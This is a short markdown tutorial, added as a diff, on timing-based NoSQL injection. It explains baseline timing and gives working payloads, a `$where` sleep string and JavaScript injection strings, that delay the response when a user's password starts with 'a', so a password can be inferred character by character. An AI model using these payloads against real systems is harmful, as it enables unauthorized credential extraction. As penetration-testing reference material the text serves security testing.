@@ -1,0 +1,15 @@
+## NoSQL - Timing based injection
+
+### Steps
+1. Load the page several times to determine a baseline loading time.
+2. Insert a timing based payload into the input. A timing based payload causes an intentional delay in the response when executed. For example, `{"$where": "sleep(5000)"}` causes an intentional delay of 5000 ms on successful injection.
+3. Identify whether the response loads more slowly. This indicates a successful injection.
+
+The following timing based payloads will trigger a time delay if the password beings with the letter a:
+
+```sql
+admin'+function(x){var waitTill = new Date(new Date().getTime() + 5000);while((x.password[0]==="a") && waitTill > new Date()){};}(this)+'admin'+function(x){if(x.password[0]==="a"){sleep(5000)};}(this)+'
+```
+```sql
+admin'+function(x){if(x.password[0]==="a"){sleep(5000)};}(this)+'
+```
